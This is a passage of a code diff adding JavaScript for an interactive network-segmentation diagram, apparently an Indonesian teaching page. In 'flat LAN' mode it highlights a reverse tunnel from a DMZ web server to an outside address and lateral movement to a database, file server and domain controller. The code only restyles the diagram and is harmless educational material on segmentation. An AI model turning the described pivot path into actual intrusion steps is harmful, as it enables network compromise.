+      if (fTun) { fTun.setAttribute('stroke', '#f87171'); fTun.setAttribute('opacity', '1'); fTun.setAttribute('stroke-dasharray', '6 4'); }
+      if (fTunP) { fTunP.setAttribute('fill', '#1b1418'); fTunP.setAttribute('stroke', 'rgba(248,113,113,0.5)'); }
+      if (fTunT) { fTunT.textContent = 'REV :11601'; fTunT.setAttribute('fill', '#fca5a5'); }
+      if (fDB) { fDB.setAttribute('stroke', '#f87171'); fDB.setAttribute('opacity', '1'); fDB.setAttribute('stroke-dasharray', '6 4'); }
+      if (fDBP) { fDBP.setAttribute('fill', '#1b1418'); fDBP.setAttribute('stroke', 'rgba(248,113,113,0.5)'); }
+      if (fDBT) { fDBT.textContent = 'ANY -> :5432'; fDBT.setAttribute('fill', '#fca5a5'); }
+      if (fFS) { fFS.setAttribute('stroke', '#f87171'); fFS.setAttribute('opacity', '1'); fFS.setAttribute('stroke-dasharray', '6 4'); }
+      if (fFSP) { fFSP.setAttribute('fill', '#1b1418'); fFSP.setAttribute('stroke', 'rgba(248,113,113,0.5)'); }
+      if (fFST) { fFST.textContent = ':445 / :22'; fFST.setAttribute('fill', '#fca5a5'); }
+      if (fDC) { fDC.setAttribute('stroke', '#f87171'); fDC.setAttribute('opacity', '1'); fDC.setAttribute('stroke-dasharray', '6 4'); }
+      if (fDCP) { fDCP.setAttribute('fill', '#1b1418'); fDCP.setAttribute('stroke', 'rgba(248,113,113,0.5)'); }
+      if (fDCT) { fDCT.textContent = ':389 / :3389'; fDCT.setAttribute('fill', '#fca5a5'); }
+
+      if (blkTun) blkTun.setAttribute('opacity', '0');
+      if (blkFS) blkFS.setAttribute('opacity', '0');
+      if (blkDC) blkDC.setAttribute('opacity', '0');
+
+      if (dbBox) { dbBox.setAttribute('fill', '#231215'); dbBox.setAttribute('stroke', '#f87171'); }
+      if (fsBox) { fsBox.setAttribute('fill', '#231215'); fsBox.setAttribute('stroke', '#f87171'); }
+      if (dcBox) { dcBox.setAttribute('fill', '#231215'); dcBox.setAttribute('stroke', '#f87171'); }
+      if (dbSub) { dbSub.textContent = 'TEREKSPOS PENUH'; dbSub.setAttribute('fill', '#fca5a5'); }
+      if (fsSub) { fsSub.textContent = 'LATERAL MOVEMENT'; fsSub.setAttribute('fill', '#fca5a5'); }
+      if (dcSub) { dcSub.textContent = 'DOMAIN TAKEOVER'; dcSub.setAttribute('fill', '#fca5a5'); }
+
+      if (badge) { badge.className = 'cs-badge-red'; badge.textContent = 'BLAST RADIUS: 95% (KRITIS)'; }
+      if (meter) { meter.style.width = '95%'; meter.style.background = 'var(--coral)'; }
+      if (con) con.textContent = 'Mode Flat Corporate LAN: web-dmz01 (10.10.20.15) bebas membangun reverse tunnel ke 198.51.100.77:11601 tanpa diblokir egress filter, lalu melompat ke DB (:5432), File Server (:445/:22), dan Domain Controller (:389/:3389).';
+    }
+  }
+
+  if (pivWrap) {
+    var pivBtns = pivWrap.querySelectorAll('.cs-pill-btn');
+    pivBtns.forEach(function(b){
+      b.addEventListener('click', function(){
+        pivBtns.forEach(function(x){ x.classList.remove('active'); });
+        b.classList.add('active');
+        setPivMode(b.getAttribute('data-mode') || 'flat');
+      });
+    });
+  }
+  setPivMode('flat');
+})();
+</script>
